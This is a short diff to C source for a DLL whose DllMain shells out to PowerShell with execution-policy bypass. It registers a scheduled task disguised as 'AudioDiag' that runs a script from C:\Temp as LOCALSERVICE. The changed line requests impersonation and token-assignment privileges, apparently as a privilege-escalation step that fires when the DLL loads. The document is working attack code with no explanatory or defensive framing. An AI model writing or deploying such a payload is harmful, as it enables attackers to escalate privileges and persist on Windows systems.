@@ -8,7 +8,7 @@ BOOL WINAPI DllMain(HANDLE hDll, DWORD dwReason, LPVOID lpReserved)
     {
         system("powershell -ep bypass -c \""
         "[String[]]$Privs = 'SeAssignPrimaryTokenPrivilege','SeAuditPrivilege','SeChangeNotifyPrivilege','SeCreateGlobalPrivilege','SeImpersonatePrivilege','SeIncreaseQuotaPrivilege';"
-        "$Principal = New-ScheduledTaskPrincipal -UserId 'LOCALSERVICE' -LogonType ServiceAccount;"
+        "$Principal = New-ScheduledTaskPrincipal -UserId 'LOCALSERVICE' -LogonType ServiceAccount -RequiredPrivilege $Privs;"
         "$Action = New-ScheduledTaskAction -Execute 'powershell.exe' -Argument '-ep bypass -f C:\\Temp\\diag.ps1';"
         "Unregister-ScheduledTask -TaskName 'AudioDiag' -Confirm:$false -ErrorAction SilentlyContinue;"
         "Register-ScheduledTask -TaskName 'AudioDiag' -Action $Action -Principal $Principal -Force;"
@@ -17,3 +17,4 @@ BOOL WINAPI DllMain(HANDLE hDll, DWORD dwReason, LPVOID lpReserved)
     }
     return TRUE;
 }
+
